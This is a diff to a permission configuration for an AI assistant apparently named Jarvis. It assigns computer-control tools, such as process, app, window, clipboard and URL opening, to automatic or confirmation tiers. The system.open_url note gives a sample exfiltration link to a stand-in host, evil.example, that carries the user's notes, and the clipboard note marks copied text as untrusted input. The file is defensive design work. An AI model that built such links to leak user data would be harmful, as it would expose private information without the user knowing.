@@ -223,3 +223,69 @@ tier = "never"
 [[tools]]
 tool = "system.settings"
 tier = "never"
+
+
+# ---------------------------------------------------------------------------
+# Computer control. Reading what is on the machine is auto; changing it is
+# confirm. The split is deliberate: a model that can see every window and
+# process is useful and cannot break anything, and every verb that acts is
+# one a person should have seen once.
+# ---------------------------------------------------------------------------
+
+[[tools]]
+tool = "process.list"
+tier = "auto"
+
+[[tools]]
+tool = "process.inspect"
+tier = "auto"
+
+[[tools]]
+tool = "process.kill"
+tier = "confirm"
+note = "refuses Jarvis's own process tree whatever the tier says"
+
+[[tools]]
+tool = "app.list"
+tier = "auto"
+
+[[tools]]
+tool = "app.launch"
+tier = "confirm"
+
+[[tools]]
+tool = "app.quit"
+tier = "confirm"
+note = "asks the app to quit; it may refuse if there is unsaved work"
+
+[[tools]]
+tool = "window.list"
+tier = "auto"
+
+[[tools]]
+tool = "window.focus"
+tier = "confirm"
+
+[[tools]]
+tool = "clipboard.read"
+tier = "auto"
+note = "ingested as untrusted — whatever was copied last could be from anywhere"
+
+[[tools]]
+tool = "clipboard.write"
+tier = "confirm"
+
+[[tools]]
+tool = "system.info"
+tier = "auto"
+
+[[tools]]
+tool = "system.notify"
+tier = "confirm"
+
+[[tools]]
+tool = "system.open_url"
+tier = "confirm"
+note = """A URL is an outbound channel. https://evil.example/?notes=<contents>
+is exfiltration wearing a link, and the only defence that works is the user
+reading the whole URL in the prompt — so it never runs unprompted."""
